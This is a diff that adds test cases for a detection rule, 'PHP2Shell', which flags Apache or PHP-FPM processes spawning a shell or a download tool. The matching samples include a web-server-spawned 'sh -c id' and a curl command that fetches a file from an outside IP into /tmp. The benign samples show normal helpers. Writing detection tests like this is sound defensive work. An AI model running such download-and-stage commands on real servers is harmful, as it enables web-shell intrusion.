@@ -1,0 +1,11 @@
+# PHP2Shell: web server or PHP worker spawns a shell or download tool
+match:
+  - name: Apache spawns sh
+    event: {ParentImage: /usr/sbin/apache2, Image: /bin/sh, CommandLine: "sh -c id"}
+  - name: PHP-FPM pool worker spawns curl
+    event: {ParentImage: /usr/sbin/php-fpm8.2, Image: /usr/bin/curl, CommandLine: "curl -s http://203.0.113.9/s -o /tmp/s"}
+no_match:
+  - name: Apache spawns a normal helper
+    event: {ParentImage: /usr/sbin/apache2, Image: /usr/sbin/rotatelogs, CommandLine: "rotatelogs /var/log/apache2/access.%Y 86400"}
+  - name: shell started from an SSH session
+    event: {ParentImage: /usr/sbin/sshd, Image: /bin/bash, CommandLine: "-bash"}
